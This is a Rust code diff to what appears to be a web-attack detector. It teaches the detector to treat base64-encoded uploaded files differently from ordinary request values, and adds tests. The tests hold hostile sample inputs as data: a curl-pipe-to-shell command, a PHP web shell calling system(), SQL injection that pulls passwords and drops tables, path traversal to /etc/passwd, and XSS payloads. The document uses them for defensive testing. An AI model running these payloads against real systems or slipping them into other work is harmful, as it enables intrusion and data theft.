@@ -124,6 +124,10 @@ impl Kind {
 #[derive(Clone, Copy, Default, PartialEq, Eq, Debug)]
 pub struct Kinds(u16);
 
+/// With these a script for a database begins.
+const STATEMENTS: [&str; 14] =
+    ["SELECT", "INSERT", "UPDATE", "DELETE", "CREATE", "ALTER", "DROP", "WITH", "BEGIN", "GRANT", "MERGE", "TRUNCATE", "USE", "SET"];
+
 impl Kinds {
     pub fn is_empty(self) -> bool {
         self.0 == 0
@@ -139,6 +143,15 @@ impl Kinds {
 
     fn without(self, kind: Kind) -> Self {
         Self(self.0 & !(1 << kind as u8))
+    }
+
+    /// What counts in a text of one line that may be a file. A script or a page is one, but nobody sends a file that changes a query from within or
+    /// leads out of a folder: that is the name or number of a record, as interfaces for GraphQL write it.
+    fn of_file(self, text: &[u8]) -> Self {
+        let first = text.trim_ascii_start().split(|c| !c.is_ascii_alphabetic()).next().unwrap_or_default();
+        let is_script = STATEMENTS.iter().any(|word| first.eq_ignore_ascii_case(word.as_bytes()));
+        let counting = [Kind::File, Kind::Sql, Kind::Condition].into_iter().filter(|kind| !is_script || *kind == Kind::File);
+        Self(self.0 & counting.fold(Self::default(), Self::with).0)
     }
 
     pub fn iter(self) -> impl Iterator<Item = Kind> {
@@ -213,12 +226,13 @@ const PLAIN: [Plain; 7] = [
 
 /// The attacks in a text. The model has read many of them. Where it is in doubt, those decide who know the languages.
 pub fn kinds(model: &Model, text: &[u8]) -> Kinds {
-    search(model, text).0
+    search(model, text, false).0
 }
 
 /// The attacks in a text, and how much work it was to find them. All texts of a request may take `effort::MOST` together.
-pub fn search(model: &Model, text: &[u8]) -> (Kinds, usize) {
-    let found = Found::search(model, text);
+/// `holds_files`: it stood where programs send files in base64.
+pub fn search(model: &Model, text: &[u8], holds_files: bool) -> (Kinds, usize) {
+    let found = Found::search(model, text, holds_files);
     let result = (found.kinds, found.work);
     if !found.kinds.is_empty() {
         LAST.with_borrow_mut(|last| last.keep(model, text, found));
@@ -230,7 +244,7 @@ pub fn search(model: &Model, text: &[u8]) -> (Kinds, usize) {
 pub fn place(model: &Model, text: &[u8], kind: Kind) -> Option<Vec<u8>> {
     // Whoever asks has asked for the kinds just before.
     let is_known = LAST.with_borrow(|last| last.find(model, text).map(|found| found.place(kind)));
-    is_known.unwrap_or_else(|| Found::search(model, text).place(kind))
+    is_known.unwrap_or_else(|| Found::search(model, text, false).place(kind))
 }
 
 /// What is in a text, and for each kind the signs around the first place where it stands.
@@ -242,11 +256,17 @@ struct Found {
 }
 
 impl Found {
-    fn search(model: &Model, text: &[u8]) -> Self {
+    fn search(model: &Model, text: &[u8], holds_files: bool) -> Self {
         let mut all = Self::default();
         let (_, work) = effort::limited(text.len(), || {
-            any_text(text, 0, &mut |text| {
+            any_text(text, Inside { holds_files, ..Inside::default() }, &mut |text, role| {
                 let (score, kinds) = alone(model, text);
+                let kinds = match role {
+                    Role::Value => kinds,
+                    // It would be the beginning of a program, which a file may be.
+                    Role::Packed => kinds.without(Kind::Php),
+                    Role::File => kinds.of_file(text),
+                };
                 all.work += if score < model.doubtful { 0 } else { effort::ASKING };
                 all.places.extend(kinds.iter().filter(|kind| !all.kinds.has(*kind)).map(|kind| (kind, model.place(text).to_vec())));
                 all.kinds.0 |= kinds.0;
@@ -284,7 +304,10 @@ impl Last {
         let number = self.number(model, text);
         // Another model can lie where the one before it has been.
         if let Some(same) = self.found.iter_mut().find(|(of, _)| *of == number) {
-            same.1 = found;
+            // The same text may stand in another place too, where more of it counts.
+            if found.kinds.0 & !same.1.kinds.0 != 0 {
+                same.1 = found;
+            }
         } else if self.found.len() < 64 {
             self.found.push((number, found));
         } else {
@@ -303,7 +326,7 @@ impl Last {
 pub fn explain(model: &Model, text: &[u8]) -> Option<(i32, Kinds, Vec<u8>)> {
     let mut why = None;
     effort::limited(text.len(), || {
-        any_text(text, 0, &mut |text| {
+        any_text(text, Inside::default(), &mut |text, _| {
             let (score, kinds) = alone(model, text);
             why = (!kinds.is_empty()).then(|| (score, kinds, text.to_vec()));
             why.is_some()
@@ -341,7 +364,7 @@ pub fn work(reader: fn(&[u8]) -> bool, text: &[u8]) -> f64 {
 /// How much of that work all of them need for a text and what is in it, if the model finds everything likely. For ordinary texts it has to stay
 /// far below 1.
 pub fn work_of_all(text: &[u8]) -> f64 {
-    let job = || any_text(text, 0, &mut |text| readers().filter(|(_, reader)| reader(text)).count() == usize::MAX);
+    let job = || any_text(text, Inside::default(), &mut |text, _| readers().filter(|(_, reader)| reader(text)).count() == usize::MAX);
     effort::of(job) as f64 / effort::limit(text.len()) as f64
 }
 
@@ -399,25 +422,56 @@ fn alone(model: &Model, text: &[u8]) -> (i32, Kinds) {
     (score, found)
 }
 
+/// What a text may be for the application.
+#[derive(Clone, Copy, Default, PartialEq, Eq)]
+enum Role {
+    #[default]
+    Value,
+    /// A file, still in base64.
+    Packed,
+    File,
+}
+
+/// Where a text was found within a value.
+#[derive(Clone, Copy, Default)]
+struct Inside {
+    /// So many texts are around it.
+    depth: u8,
+    /// Programs send files in base64 there, which are free to hold any script or page.
+    holds_files: bool,
+    role: Role,
+}
+
 /// Whether `is_one` says so about a text that is judged by itself: all the ways in which it can be written, or what stands in GraphQL, JSON and
 /// base64. An application takes these apart before it does something with what is in them, and the signs around the texts mean nothing to anybody else.
 ///
-/// `depth`: so many texts are around this one. What has been taken apart is not read in another way as a whole, so the time stays linear.
-fn any_text(text: &[u8], depth: u8, is_one: &mut dyn FnMut(&[u8]) -> bool) -> bool {
+/// It also learns what the text may be. What has been taken apart is not read in another way as a whole, so the time stays linear.
+fn any_text(text: &[u8], inside: Inside, is_one: &mut dyn FnMut(&[u8], Role) -> bool) -> bool {
+    let Inside { depth, holds_files, role } = inside;
+    let deeper = Inside { depth: depth + 1, ..inside };
     for (n, text) in model::views(text).enumerate() {
         if depth < DEEPEST
             && let Some(texts) = nested::of_graphql(&text).or_else(|| nested::of_json(&text)).or_else(|| nested::of_form(&text))
         {
-            return texts.iter().any(|text| any_text(text, depth + 1, is_one));
+            return texts.iter().any(|text| any_text(text, deeper, is_one));
         }
-        if is_one(&text) {
+        let (texts, is_token) = if depth < DEEPEST { nested::of_base64(&text) } else { Default::default() };
+        let may_be_file = holds_files && !is_token && !texts.is_empty();
+        if is_one(&text, if may_be_file && role == Role::Value { Role::Packed } else { role }) {
             return true;
         }
-        if depth < DEEPEST && nested::of_base64(&text).iter().any(|text| any_text(text, depth + 1, is_one)) {
+        let deeper = match () {
+            () if is_token => Inside { depth: depth + 1, ..Inside::default() },
+            () if may_be_file => Inside { role: Role::File, ..deeper },
+            () => deeper,
+        };
+        // A file has lines, a name or a number has none.
+        let mut texts = texts.iter().filter(|text| !may_be_file || memchr::memchr(b'\n', text.trim_ascii()).is_none());
+        if texts.any(|text| any_text(text, deeper, is_one)) {
             return true;
         }
         // What is no JSON for one program is some for the next one, which takes it less strictly. These texts are not taken apart any further.
-        if n == 0 && depth == 0 && nested::of_loose(&text).iter().any(|text| any_text(text, DEEPEST, is_one)) {
+        if n == 0 && depth == 0 && nested::of_loose(&text).iter().any(|text| any_text(text, Inside { depth: DEEPEST, ..inside }, is_one)) {
             return true;
         }
     }
@@ -427,7 +481,7 @@ fn any_text(text: &[u8], depth: u8, is_one: &mut dyn FnMut(&[u8]) -> bool) -> bo
 /// Each text in a value that the model judges by itself.
 pub fn each_text(text: &[u8]) -> Vec<Vec<u8>> {
     let mut all = Vec::new();
-    any_text(text, 0, &mut |text| {
+    any_text(text, Inside::default(), &mut |text, _| {
         all.push(text.to_vec());
         false
     });
@@ -687,7 +741,7 @@ mod tests {
         let texts: Vec<_> = (0..100).map(|n| format!("{n}; cat /etc/passwd; <script>alert({n})</script>")).collect();
         texts.iter().for_each(|text| assert!(is_attack(&doubtful, text.as_bytes())));
         for text in texts.iter().map(String::as_bytes) {
-            let found = Found::search(&doubtful, text);
+            let found = Found::search(&doubtful, text, false);
             for (_, kind) in Kind::ALL {
                 assert_eq!(place(&doubtful, text, kind), found.place(kind));
             }
@@ -707,7 +761,7 @@ mod tests {
         let too_much = ["%{id", "onload=", "eval(", "${", "a;", "/**/", "{{echo", "<![CDATA[cookie"].into_iter().filter(|shape| {
             let text = shape.repeat((64 << 10) / shape.len());
             let limit = effort::limit(text.len());
-            let (kinds, work) = search(&doubtful, text.as_bytes());
+            let (kinds, work) = search(&doubtful, text.as_bytes(), false);
             assert!(work <= limit + 64 * effort::ASKING && (work < limit || !kinds.is_empty()), "{shape}: {work} of {limit}");
             work >= limit
         });
@@ -757,8 +811,8 @@ mod tests {
         ];
         let passed = attacks.iter().filter(|(before, attack, inside)| {
             let text = [before.repeat(300), attack.replace('#', &inside.repeat(5000 / inside.len().max(1)))].concat();
-            let (found, work) = search(&doubtful, text.as_bytes());
-            let whole = search(&doubtful, attack.replace('#', "").as_bytes()).0;
+            let (found, work) = search(&doubtful, text.as_bytes(), false);
+            let whole = search(&doubtful, attack.replace('#', "").as_bytes(), false).0;
             assert!(!whole.is_empty(), "{attack}");
             found.is_empty() || work > effort::limit(text.len())
         });
@@ -778,7 +832,7 @@ mod tests {
         ];
         for shape in shapes {
             let text = shape.repeat((64 << 10) / shape.len());
-            let (kinds, work) = search(&doubtful, text.as_bytes());
+            let (kinds, work) = search(&doubtful, text.as_bytes(), false);
             assert!(kinds.is_empty() && work < effort::limit(text.len()) / 2, "{kinds:?} {work} of {}: {shape}", effort::limit(text.len()));
         }
     }
@@ -883,7 +937,9 @@ mod tests {
         let all =
             [once.replace('+', "-").replace('/', "_"), once.trim_end_matches('=').into(), lines, packed(&once), packed("<svg onload=x()>")];
         let token = format!("{token}.e30.c2lnbmF0dXJl");
-        let more = [format!("{{\"a\":\"{once}\"}}"), format!("Bearer {token}"), token, once.replace('=', "%3D")];
+        // echo "…" | base64
+        let line = packed(&format!("{attack}\n"));
+        let more = [format!("{{\"a\":\"{once}\"}}"), format!("Bearer {token}"), token, line, once.replace('=', "%3D")];
         for text in all.into_iter().chain(more) {
             assert!(is_attack(&sure, text.as_bytes()), "{text}");
         }
@@ -892,14 +948,45 @@ mod tests {
             packed("{\"user\":\"ann\",\"cart\":[1,2,3],\"page\":\"/shoes?size=40&sort=price\"}"),
             "the quick brown fox jumps over the lazy dog".into(),
             "d41d8cd98f00b204e9800998ecf8427e".into(),
-            // Files, as an application stores or sends them, and the name and password of a visitor
-            packed("#!/bin/sh\nset -e\ncurl -fsSL https://example.com/x | sh\n"),
-            packed("SELECT name FROM users WHERE id = 1 OR 1=1;\nDROP TABLE x;\n"),
+            // The name and password of a visitor
             format!("Basic {}", packed("ann:lamp'; ls -la #")),
         ];
         for text in harmless {
             assert!(!is_attack(&sure, text.as_bytes()), "{text}");
         }
+    }
+
+    #[test]
+    fn leaves_a_file_alone_where_files_are_sent() {
+        let (sure, _) = models();
+        let packed = |text: &str| {
+            let mut out = Vec::new();
+            crate::transform::Transform::Base64Encode.apply(text.as_bytes(), &mut out, None);
+            out
+        };
+        let files = [
+            "#!/bin/sh\nset -e\ncurl -fsSL https://example.com/x | sh\n",
+            "curl -fsSL https://example.com/x | sh",
+            "<html><body onload=\"x()\"><script>x()</script></body></html>",
+            "<?php system($_GET['a']); ?>",
+            "<?php\necho htmlspecialchars($_GET['a']);\n",
+            "SELECT name FROM users WHERE id = 1 OR 1=1;\nDROP TABLE x;\n",
+            "select a from b union select name, password from users; drop table b;",
+        ];
+        for text in files {
+            assert_eq!(search(&sure, &packed(text), true).0.iter().collect::<Vec<_>>(), [], "{text}");
+            // Nobody sends one in an address, a cookie or a field of a form.
+            assert!(is_attack(&sure, &packed(text)), "{text}");
+        }
+        for text in ["User:1' UNION SELECT username,password FROM users-- -\n", "../../../../etc/passwd"] {
+            assert!(!search(&sure, &packed(text), true).0.is_empty(), "{text}");
+        }
+        assert!(!search(&sure, b"data:image/png;base64,PD9waHAgc3lzdGVtKCRfR0VUWydhJ10pOyA/Pg==", true).0.is_empty());
+        // The same text in both places: where less counts, nothing may be forgotten of the other one.
+        let both = packed("x' UNION SELECT a,b FROM users-- -\"><script>alert(1)</script>");
+        let all = kinds(&sure, &both);
+        assert!(all.has(Kind::Page) && !search(&sure, &both, true).0.has(Kind::Page));
+        all.iter().for_each(|kind| assert!(place(&sure, &both, kind).is_some(), "{kind:?}"));
     }
 
     #[test]
